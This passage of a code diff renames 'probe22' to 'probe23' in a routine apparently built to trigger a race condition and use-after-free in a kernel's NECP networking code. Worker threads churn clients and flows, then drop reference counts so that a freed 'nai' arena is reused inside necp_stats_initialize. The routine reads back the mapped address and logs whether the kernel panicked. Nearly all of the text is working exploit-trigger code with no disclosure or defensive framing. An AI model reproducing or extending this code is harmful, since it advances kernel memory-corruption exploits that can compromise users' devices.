+            [[ProbeLog shared] log:@"probe23: B%d churn done, stopping burst{cyc=%ld,add=%ld,rm=%ld,aerr=%ld,rerr=%ld} add{cyc=%ld,af=%ld,rf=%ld,err=%ld} t=%.3f",
                 attempt,
-                (long)atomic_load(&g_p22_burst_cycles), (long)atomic_load(&g_p22_burst_add_ok),
-                (long)atomic_load(&g_p22_burst_rm_ok), (long)atomic_load(&g_p22_burst_add_err),
-                (long)atomic_load(&g_p22_burst_rm_err),
-                (long)atomic_load(&g_p22_cycles), (long)atomic_load(&g_p22_add_flow_ok),
-                (long)atomic_load(&g_p22_rm_flow_ok), (long)atomic_load(&g_p22_add_flow_err),
+                (long)atomic_load(&g_p23_burst_cycles), (long)atomic_load(&g_p23_burst_add_ok),
+                (long)atomic_load(&g_p23_burst_rm_ok), (long)atomic_load(&g_p23_burst_add_err),
+                (long)atomic_load(&g_p23_burst_rm_err),
+                (long)atomic_load(&g_p23_cycles), (long)atomic_load(&g_p23_add_flow_ok),
+                (long)atomic_load(&g_p23_rm_flow_ok), (long)atomic_load(&g_p23_add_flow_err),
                 vnl_now() - ta];
-            atomic_store(&g_p22_stop, 241);
-            for (int i = 0; i < P22_ADDER_WORKERS; i++) {
+            atomic_store(&g_p23_stop, 241);
+            for (int i = 0; i < P23_ADDER_WORKERS; i++) {
                 if (i < astarted) pthread_join(ath[i], NULL);
             }
-            [[ProbeLog shared] log:@"probe22: B%d adders joined t=%.3f", attempt, vnl_now() - ta];
+            [[ProbeLog shared] log:@"probe23: B%d adders joined t=%.3f", attempt, vnl_now() - ta];
             if (bstarted) pthread_join(bth, NULL);
-            [[ProbeLog shared] log:@"probe22: B%d burst worker joined t=%.3f", attempt, vnl_now() - ta];
+            [[ProbeLog shared] log:@"probe23: B%d burst worker joined t=%.3f", attempt, vnl_now() - ta];
 
             // 4) remove the 6 adder clients (1 stats flow each), leaving anchor only:
             //    stored walks 9-D -> 3-D one release per action-2 REMOVE; the REMOVE
             //    whose idle check sees count==3 re-arms the callout and leaves stored=2.
             int removed = 0;
-            for (int i = 0; i < P22_ADDER_WORKERS; i++) {
-                if (!p22_uuid_nonzero(wargs[i].cid)) continue;
-                long rr = p22_remove_client(fd, wargs[i].cid);
+            for (int i = 0; i < P23_ADDER_WORKERS; i++) {
+                if (!p23_uuid_nonzero(wargs[i].cid)) continue;
+                long rr = p23_remove_client(fd, wargs[i].cid);
                 int re = errno;
                 if (rr == 0) removed++;
-                [[ProbeLog shared] log:@"probe22: B%d remove_adder %d r=%ld e=%d removed=%d t=%.3f",
+                [[ProbeLog shared] log:@"probe23: B%d remove_adder %d r=%ld e=%d removed=%d t=%.3f",
                     attempt, i, rr, re, removed, vnl_now() - ta];
             }
             long racc = -1;
             int racce = 0;
-            if (p22_uuid_nonzero(acid)) {
-                racc = p22_remove_client(fd, acid);
+            if (p23_uuid_nonzero(acid)) {
+                racc = p23_remove_client(fd, acid);
                 racce = errno;
                 if (racc == 0) removed++;
             }
-            [[ProbeLog shared] log:@"probe22: B%d removed anchor client r=%ld e=%d total_removed=%d L=0 (expect stored=2-D); waiting 12s for idle callout fire t=%.3f",
+            [[ProbeLog shared] log:@"probe23: B%d removed anchor client r=%ld e=%d total_removed=%d L=0 (expect stored=2-D); waiting 12s for idle callout fire t=%.3f",
                 attempt, racc, racce, removed, vnl_now() - ta];
 
             double tw = vnl_now();
@@ -676,39 +661,40 @@ void ProbeVNLinkRace(void) {
                 double tl = vnl_now();
                 if (tl - twl >= 4.0 && (tl - tw) < 11.5) {
                     twl = tl;
-                    [[ProbeLog shared] log:@"probe22: B%d wait t=%.1f/12.0s (total t=%.3f)", attempt, tl - tw, tl - ta];
+                    [[ProbeLog shared] log:@"probe23: B%d wait t=%.1f/12.0s (total t=%.3f)", attempt, tl - tw, tl - ta];
                 }
             }
-            [[ProbeLog shared] log:@"probe22: B%d wait done t=%.3f; post-callout probes", attempt, vnl_now() - ta];
+            [[ProbeLog shared] log:@"probe23: B%d wait done t=%.3f; post-callout probes", attempt, vnl_now() - ta];
 
-            // 5) V1: fresh client + stats flow.  D=1 (active NULL) creates a NEW arena;
-            //    D=2 (active dangling) uses the freed nai inside necp_stats_initialize.
+            // 5) V1: fresh client + stats flow.  D=0 (active NULL after callout) creates
+            //    a NEW arena; D=1 (active dangling, L=0 free) uses the freed nai inside
+            //    necp_stats_initialize.
             uint8_t ncid[16];
             uint8_t nbuf[60];
             memset(ncid, 0, 16);
             memset(nbuf, 0, 60);
-            long nc = p22_add_client(fd, ncid);
+            long nc = p23_add_client(fd, ncid);
             int nce = errno;
             long nf = -1;
             int nfe = 0;
             uint64_t nu = 0;
             if (nc == 0) {
-                nf = p22_add_flow(fd, ncid, nbuf);
+                nf = p23_add_flow(fd, ncid, nbuf);
                 nfe = errno;
                 if (nf == 0) {
                     memcpy(&nu, nbuf + 52, 8);
                 }
             }
-            [[ProbeLog shared] log:@"probe22: B%d V1 post-callout add_client r=%ld e=%d add_flow r=%ld e=%d uaddr=%llu safe=%d vec=%d t=%.3f",
-                attempt, nc, nce, nf, nfe, nu, p22_safe_read(nu), p22_mapping_vec(nu), vnl_now() - ta];
+            [[ProbeLog shared] log:@"probe23: B%d V1 post-callout add_client r=%ld e=%d add_flow r=%ld e=%d uaddr=%llu safe=%d vec=%d t=%.3f",
+                attempt, nc, nce, nf, nfe, nu, p23_safe_read(nu), p23_mapping_vec(nu), vnl_now() - ta];
 
-            [[ProbeLog shared] log:@"probe22: B%d closing fd now t=%.3f", attempt, vnl_now() - ta];
+            [[ProbeLog shared] log:@"probe23: B%d closing fd now t=%.3f", attempt, vnl_now() - ta];
             close(fd);
-            [[ProbeLog shared] log:@"probe22: B%d closed cleanly without panic (D<=0 at this attempt); next attempt t=%.3f",
+            [[ProbeLog shared] log:@"probe23: B%d closed cleanly without panic (D<=0 at this attempt); next attempt t=%.3f",
                 attempt, vnl_now() - ta];
             usleep(150000);
         }
     }
 
-    [[ProbeLog shared] log:@"probe22: all attempts completed without panic"];
+    [[ProbeLog shared] log:@"probe23: all attempts completed without panic"];
 }
